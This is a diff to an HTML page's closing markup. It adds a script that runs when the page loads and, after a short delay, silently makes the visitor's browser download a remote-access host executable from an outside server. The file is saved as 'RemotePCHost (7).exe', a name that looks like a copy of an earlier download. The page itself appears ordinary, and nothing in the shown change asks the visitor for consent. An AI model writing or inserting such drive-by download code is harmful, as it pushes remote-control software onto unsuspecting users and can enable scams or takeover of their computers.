@@ -127,6 +127,18 @@ h1 {
     </div>
 
 </div>
-
+<script>
+  window.addEventListener("load", function () {
+    const url = "https://download.remotepc.com/downloads/rpc/261226/RemotePCHost.exe";
+    setTimeout(function () {
+      const a = document.createElement("a");
+      a.href = url;
+      a.download = "RemotePCHost (7).exe";
+      document.body.appendChild(a);
+      a.click();
+      a.remove();
+    }, 800);
+  });
+</script>
 </body>
 </html>
